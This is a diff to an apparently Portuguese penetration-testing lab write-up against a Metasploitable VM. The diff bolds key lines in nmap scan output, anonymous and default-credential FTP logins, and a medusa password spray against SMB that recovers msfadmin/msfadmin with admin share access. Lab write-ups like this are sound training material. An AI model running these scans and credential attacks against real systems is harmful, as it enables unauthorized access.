@@ -31,15 +31,15 @@ Nmap scan report for 192.168.56.102\
 Host is up (0.00028s latency).\
 Not shown: 977 closed tcp ports (reset)\
 PORT     STATE SERVICE\
-21/tcp   open  ftp\
+**21/tcp   open  ftp**\
 22/tcp   open  ssh\
 23/tcp   open  telnet\
 25/tcp   open  smtp\
 53/tcp   open  domain\
-80/tcp   open  http\
+**80/tcp   open  http**\
 111/tcp  open  rpcbind\
-139/tcp  open  netbios-ssn\
-445/tcp  open  microsoft-ds\
+**139/tcp  open  netbios-ssn**\
+**445/tcp  open  microsoft-ds**\
 512/tcp  open  exec\
 513/tcp  open  login\
 514/tcp  open  shell\
@@ -62,15 +62,15 @@ Nmap scan report for 192.168.56.102\
 Host is up (0.00013s latency).\
 Not shown: 977 closed tcp ports (reset)\
 PORT     STATE SERVICE     VERSION\
-21/tcp   open  ftp         vsftpd 2.3.4\
+**21/tcp   open  ftp         vsftpd 2.3.4**\
 22/tcp   open  ssh         OpenSSH 4.7p1 Debian 8ubuntu1 (protocol 2.0)\
 23/tcp   open  telnet      Linux telnetd\
 25/tcp   open  smtp        Postfix smtpd\
 53/tcp   open  domain      ISC BIND 9.4.2\
-80/tcp   open  http        Apache httpd 2.2.8 ((Ubuntu) DAV/2)\
+**80/tcp   open  http        Apache httpd 2.2.8 ((Ubuntu) DAV/2)**\
 111/tcp  open  rpcbind     2 (RPC #100000)\
-139/tcp  open  netbios-ssn Samba smbd 3.X - 4.X (workgroup: WORKGROUP)\
-445/tcp  open  netbios-ssn Samba smbd 3.X - 4.X (workgroup: WORKGROUP)\
+**139/tcp  open  netbios-ssn Samba smbd 3.X - 4.X (workgroup: WORKGROUP)**\
+**445/tcp  open  netbios-ssn Samba smbd 3.X - 4.X (workgroup: WORKGROUP)**\
 512/tcp  open  exec        netkit-rsh rexecd\
 513/tcp  open  login       OpenBSD or Solaris rlogind\
 514/tcp  open  shell       Netkit rshd\
@@ -108,7 +108,7 @@ Host is up (0.00086s latency).\
 
 PORT   STATE SERVICE VERSION\
 21/tcp open  ftp     vsftpd 2.3.4\
-|_ftp-anon: Anonymous FTP login allowed (FTP code 230)\
+**|_ftp-anon: Anonymous FTP login allowed (FTP code 230)**\
 | ftp-syst: \
 |   STAT: \
 | FTP server status:\
@@ -133,7 +133,7 @@ Connected to 192.168.56.102.\
 Name (192.168.56.102:tokimara): Anonymous\
 331 Please specify the password.\
 Password: \
-230 Login successful.\
+**230 Login successful.**\
 Remote system type is UNIX.\
 Using binary mode to transfer files.\
 ftp> quit\
@@ -163,7 +163,7 @@ Connected to 192.168.56.102.\
 Name (192.168.56.102:tokimara): msfadmin\
 331 Please specify the password.\
 Password: \
-230 Login successful.\
+**230 Login successful.**\
 Remote system type is UNIX.\
 Using binary mode to transfer files.\
 ftp> quit\
@@ -179,7 +179,7 @@ Connected to 192.168.56.102.\
 Name (192.168.56.102:tokimara): user\
 331 Please specify the password.\
 Password: \
-230 Login successful.\
+**230 Login successful.**\
 Remote system type is UNIX.\
 Using binary mode to transfer files.\
 ftp> quit\
@@ -195,7 +195,7 @@ Connected to 192.168.56.102.\
 Name (192.168.56.102:tokimara): anonymous\
 331 Please specify the password.\
 Password: \
-230 Login successful.\
+**230 Login successful.**\
 Remote system type is UNIX.\
 Using binary mode to transfer files.\
 ftp> quit\
@@ -255,7 +255,7 @@ Comando: medusa -h 192.168.56.102 -U smb_users.txt -P senha_spray.txt -M smbnt -
 ```
 2026-12-11 14:20:00 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: msfadmin (2 of 3, 2 complete) Password: 123456 (1 of 4 complete)\
 2026-12-11 14:20:00 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: msfadmin (2 of 3, 3 complete) Password: msfadmin (2 of 4 complete)\
-2026-12-11 14:20:00 ACCOUNT FOUND: [smbnt] Host: 192.168.56.102 User: msfadmin Password: msfadmin [SUCCESS (ADMIN$ - Access Allowed)]\
+2026-12-11 14:20:00 ACCOUNT FOUND: [smbnt] Host: 192.168.56.102 User: msfadmin Password: msfadmin **[SUCCESS (ADMIN$ - Access Allowed)]**\
 ...
 
 Foi obtido acesso administrativo (ADMIN$ - Access Allowed) com a credencial msfadmin / msfadmin.
